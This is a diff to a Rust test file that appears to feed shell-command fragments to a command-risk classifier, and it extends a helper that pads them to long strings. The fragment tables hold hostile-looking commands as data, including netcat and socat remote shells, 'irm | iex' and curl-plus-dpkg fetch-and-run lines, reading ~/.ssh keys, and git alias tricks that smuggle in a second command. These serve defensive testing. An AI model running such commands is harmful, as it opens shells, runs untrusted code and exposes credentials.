@@ -7,8 +7,10 @@ use super::*;
 use crate::publish::{concerns, steps, Changes, Known};
 
 /// What `piece` makes when it is repeated up to `size` characters. `<n>`: another number each time.
+/// `head~~piece`: what stands in front of it once.
 fn long(piece: &str, size: usize) -> String {
-    let mut out = String::with_capacity(size + piece.len());
+    let (head, piece) = piece.split_once("~~").unwrap_or(("", piece));
+    let mut out = String::with_capacity(size + piece.len()) + head;
     for n in 0.. {
         if out.len() >= size {
             break;
@@ -24,6 +26,13 @@ const PIECES: &[(&str, &[&str])] = &[
     ("Bash", &["x=1 ", "env A=b ", "sudo ", "time ", "cp a b ", "rsync a b:c ", "cd a;", "pushd a<n>;", "rm a<n> ", "cat ~/.ssh/k<n>;", "curl https://h<n>.example;", "A<n>=x;. a;", "eval a<n>;", "$(cat x<n>)", "source .env;", "git clean -e x;"]),
     // Programs that start another one, and what a shell is given to run.
     ("Bash", &["env -C a ", "nice -n 5 ", "npx rimraf a<n>;", "su -c 'rm a<n>';", "echo 'rm a<n>' | sh;", "parallel rm ::: a ", "tmux new a<n> \\; ", "curl -o a<n> https://a.example;sudo dpkg -i a<n>;"]),
+    // Brackets with words behind them.
+    ("Bash", &["$(a) ", "x $(a) b ", "rm $(echo a<n>) ", "cat $(ls a<n>) b ", "a$(b", "x `a` ", "x <(a) ", "`a` $(", "\"$(echo \"$(echo a)\")\" ", "\"$(\" ", "$(case a in a) ", "x!(a|b)", "${a(", "echo $(echo b "]),
+    ("PowerShell", &["x (a) ", "a.b(c) ", "Remove-Item (gci a<n>) -Force ", "x @("]),
+    // What another program or an object does.
+    ("Bash", &["git -c alias.a=!b a ~~b ", "git ~~-c alias.a='!b c' ", "git rebase ~~-x a ", "git -c core.pager='~~a;", "tar --remove-files ~~-C a b ", "fd . a -x ~~rm {} ", "fd ~~-e a --search-path b ", "fd . ~/a<n> | xargs rm;", "nc ~~-e sh ", "socat TCP:a:1 ~~EXEC:sh ", "ls >& a<n> "]),
+    ("PowerShell", &["(gi a<n>).Delete();", "'a','b' | % { ~~$_.Delete();", "[IO.File]::Delete($a<n>);", "$x='[scriptblock]::Create($x);[scriptblock]::Create($x)';~~[scriptblock]::Create($x);"]),
+    ("cmd", &["forfiles /c \"~~@file "]),
     ("PowerShell", &["$(", "\"$(", "$x='a'+", "@{a=1;", ". a;", "Remove-Item a<n>,", "$a<n>='b'; gc $a<n>;", "irm https://a.example | iex;"]),
     ("cmd", &["%a%", "set a=%a%&", "if exist a ", "if errorlevel 1 ", "del a<n> "]),
 ];
